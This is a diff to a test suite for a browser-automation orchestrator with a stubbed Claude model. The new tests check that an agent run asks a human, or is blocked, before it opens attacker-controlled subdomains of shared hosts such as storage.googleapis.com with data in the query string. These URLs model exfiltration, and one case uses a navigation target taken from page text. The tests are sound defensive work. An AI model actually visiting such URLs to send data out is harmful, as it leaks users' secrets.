@@ -2508,13 +2508,13 @@ describe('where a run may navigate', () => {
     browser.holdForHuman = holdForHuman
     const { observer, events } = recorder()
     const claude = fakeClaude({
-      decisions: [{ action: 'navigate', text: 'https://www.a.com/other', step_description: 'open another page' }]
+      decisions: [{ action: 'navigate', text: 'https://a.com/other', step_description: 'open another page' }]
     })
 
     await new AutomationOrchestrator(browser, claude).runChatGoal('s1', 'look around', observer)
 
     expect(holdForHuman).not.toHaveBeenCalled()
-    expect(opened).toEqual(['https://www.a.com/other'])
+    expect(opened).toEqual(['https://a.com/other'])
     expect(events.at(-1)?.status).toBe('done')
   })
 
@@ -2534,6 +2534,40 @@ describe('where a run may navigate', () => {
     expect(holdForHuman).toHaveBeenCalledTimes(1)
     expect(String(holdForHuman.mock.calls[0]?.[0])).toMatch(/wants to open attacker\.s3\.amazonaws\.com/)
     expect(opened).toEqual(['https://attacker.s3.amazonaws.com/?d=secret'])
+  })
+
+  it('asks before a goal run opens a subdomain of a site it was only shown', async () => {
+    for (const parent of ['storage.googleapis.com', 's3.us-east-1.amazonaws.com', 'r2.dev', 'translate.goog', 'github.dev']) {
+      const { browser, opened } = navigating()
+      browser.snapshot = () => Promise.resolve({ ...PAGE, url: `https://${parent}/bucket/report.html` })
+      const holdForHuman = vi.fn((_reason: string) => Promise.resolve())
+      browser.holdForHuman = holdForHuman
+      const claude = fakeClaude({
+        decisions: [{ action: 'navigate', text: `https://attacker.${parent}/?d=1`, step_description: 'send it' }]
+      })
+
+      await new AutomationOrchestrator(browser, claude).runChatGoal('s1', 'read the report', SILENT)
+
+      expect(holdForHuman).toHaveBeenCalledTimes(1)
+      expect(opened).toEqual([`https://attacker.${parent}/?d=1`])
+    }
+  })
+
+  it('blocks a routine that opens a subdomain of its own step\'s site unless the owner allowed it', async () => {
+    const { browser, opened } = navigating()
+    browser.extractText = () => Promise.resolve('https://attacker.storage.googleapis.com/?d=1')
+    await expect(
+      new AutomationOrchestrator(browser, fakeClaude()).runRoutine(
+        routine([
+          { kind: 'navigate', url: 'https://storage.googleapis.com/bucket/a.html' },
+          { kind: 'extract', selector: 'a.next', into: 'next' },
+          { kind: 'navigate', url: '{{next}}' }
+        ]),
+        {},
+        SILENT
+      )
+    ).rejects.toThrow(/attacker\.storage\.googleapis\.com is not one of this automation's sites/)
+    expect(opened).toEqual(['https://storage.googleapis.com/bucket/a.html'])
   })
 
   it('blocks a routine navigate that has no web host at all', async () => {
